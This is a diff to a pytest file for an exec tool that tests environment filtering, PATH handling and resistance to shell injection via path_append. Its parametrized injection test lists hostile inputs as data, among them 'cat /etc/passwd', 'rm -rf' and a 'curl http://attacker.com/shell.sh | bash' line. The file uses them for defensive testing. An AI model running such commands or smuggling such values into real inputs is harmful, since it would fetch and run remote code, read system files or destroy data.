@@ -1,6 +1,5 @@
-"""Tests for exec tool environment isolation."""
-
 import json
+import os
 import shlex
 import sys
 
@@ -28,7 +27,6 @@ _UNIX_ONLY = pytest.mark.skipif(sys.platform == "win32", reason="Unix shell comm
     "command_mode", [pytest.param("shell", marks=_UNIX_ONLY), "argv"],
 )
 async def test_exec_child_receives_filtered_env(monkeypatch, allowed_env_keys, expected_allowed, command_mode):
-    """A successful child receives allowed values, but not secrets or unset keys."""
     monkeypatch.setenv("MY_CUSTOM_VAR", "hello-from-config")
     monkeypatch.setenv("NANOBOT_SECRET_TOKEN", "super-secret-value")
     monkeypatch.delenv("NONEXISTENT_VAR_12345", raising=False)
@@ -58,18 +56,26 @@ async def test_exec_child_receives_filtered_env(monkeypatch, allowed_env_keys, e
     }
 
 
+@_UNIX_ONLY
 @pytest.mark.asyncio
-async def test_exec_has_working_path():
-    """Basic commands should be available via the login shell's PATH."""
-    tool = ExecTool()
-    result = await tool.execute(command="echo hello")
-    assert "hello" in result
+async def test_exec_exports_a_clean_search_path_to_shell_children(monkeypatch, tmp_path):
+    parent_path = os.pathsep.join((str(tmp_path), os.defpath))
+    monkeypatch.setenv("PATH", parent_path)
+    result = await ExecTool().execute_to_completion("printenv PATH", str(tmp_path))
+    assert "Exit code: 0" in result, result
+    paths = result.splitlines()[0].split(os.pathsep)
+    assert all(os.path.isabs(path) for path in paths)
+    assert "/usr/local/bin" in paths
+    assert str(tmp_path) not in paths
+
+    configured = ExecTool(allowed_env_keys=["PATH"])
+    result = await configured.execute_to_completion("printenv PATH", str(tmp_path))
+    assert result.splitlines()[0] == parent_path
 
 
 @_UNIX_ONLY
 @pytest.mark.asyncio
 async def test_exec_path_append():
-    """The pathAppend config should be available in the command's PATH."""
     tool = ExecTool(path_append="/opt/custom/bin")
     result = await tool.execute(command="echo $PATH")
     assert "/opt/custom/bin" in result
@@ -78,7 +84,6 @@ async def test_exec_path_append():
 @_UNIX_ONLY
 @pytest.mark.asyncio
 async def test_exec_path_append_preserves_system_path():
-    """pathAppend must not clobber standard system paths."""
     tool = ExecTool(path_append="/opt/custom/bin")
     result = await tool.execute(command="ls /")
     assert "Exit code: 0" in result
@@ -87,7 +92,6 @@ async def test_exec_path_append_preserves_system_path():
 @_UNIX_ONLY
 @pytest.mark.asyncio
 async def test_exec_path_prepend_takes_lookup_precedence(tmp_path):
-    """pathPrepend should win over pathAppend for executable lookup."""
     preferred = tmp_path / "preferred"
     fallback = tmp_path / "fallback"
     preferred.mkdir()
@@ -100,13 +104,10 @@ async def test_exec_path_prepend_takes_lookup_precedence(tmp_path):
     fallback_tool.chmod(0o755)
 
     tool = ExecTool(path_prepend=str(preferred), path_append=str(fallback))
-    result = await tool.execute(command="pathprobe")
+    result = await tool.execute(command="pathprobe", yield_time_ms=5000)
 
     assert "preferred" in result
     assert "fallback" not in result
-
-
-# --- path_append injection prevention ------------------------------------
 
 
 @_UNIX_ONLY
@@ -114,19 +115,12 @@ async def test_exec_path_prepend_takes_lookup_precedence(tmp_path):
 @pytest.mark.parametrize(
     "malicious_path",
     [
-        # semicolon — classic command separator
         '/tmp/bin; echo INJECTED',
-        # command substitution via $()
         '/tmp/bin; echo $(whoami)',
-        # backtick command substitution
         "/tmp/bin; echo `id`",
-        # pipe to another command
         '/tmp/bin; cat /etc/passwd',
-        # chained with &&
         '/tmp/bin && curl http://attacker.com/shell.sh | bash',
-        # newline injection
         '/tmp/bin\necho INJECTED',
-        # mixed shell metacharacters
         '/tmp/bin; rm -rf /tmp/test_inject_marker; echo CLEANED',
     ],
 )
@@ -141,12 +135,10 @@ async def test_exec_path_append_shell_metacharacters_not_executed(malicious_path
     tool = ExecTool(path_append=malicious_path)
     result = await tool.execute(command="echo SAFE_OUTPUT")
 
-    # The original command should succeed
     assert "SAFE_OUTPUT" in result
 
-    # None of the injected payloads should have produced side-effects
     assert "INJECTED" not in result
-    assert "root:" not in result  # /etc/passwd content
+    assert "root:" not in result
 
 
 @_UNIX_ONLY
